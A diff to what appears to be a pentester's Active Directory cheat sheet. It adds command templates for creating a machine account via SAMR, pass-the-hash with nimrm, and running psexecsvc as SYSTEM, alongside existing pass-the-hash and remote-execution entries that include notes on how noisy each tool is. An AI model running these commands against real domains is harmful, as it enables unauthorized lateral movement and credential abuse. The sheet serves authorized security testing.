@@ -5,6 +5,11 @@
 
 $ ccache: fdfind -t f -e ccache . 2>/dev/null
 
+; ---- Unprivileged user stuff ----
+
+# Create machine account using SAMR
+addcomputer.py -computer-name '<new_computer_name>$' -computer-pass '<rng_password>' -dc-host '<dc_ip>' -domain-netbios '<DOMAIN>' '<DOMAIN>\<user>:<password>'
+
 ; ---- Pass-the-Hash (NT hash instead of password) ----
 
 # check admin access across a range with a hash
@@ -17,6 +22,9 @@ wmiexec.py -hashes ':<hash>' '<domain>/<user>@<ip>'
 
 # WinRM with a hash
 evil-winrm -i <ip> -u '<user>' -H '<hash>'
+
+# NimRM with a hash
+nimrm -T <ip> -A '<domain>\<user>' -N '<hash>'
 
 # RDP with a hash (restricted admin must be enabled)
 xfreerdp /u:<user> /d:<domain> /pth:<hash> /v:<ip>
@@ -47,6 +55,9 @@ klist
 
 # psexec: SYSTEM, creates a service (noisy)
 psexec.py '<domain>/<user>:<password>@<ip>'
+
+# psexecsvc: SYSTEM, creates a service (less noisy with susinternals)
+psexecsvc.py '<domain>/<user>:<password>@<ip>' -system
 
 # wmiexec: semi-interactive, runs as the user (quieter)
 wmiexec.py '<domain>/<user>:<password>@<ip>'
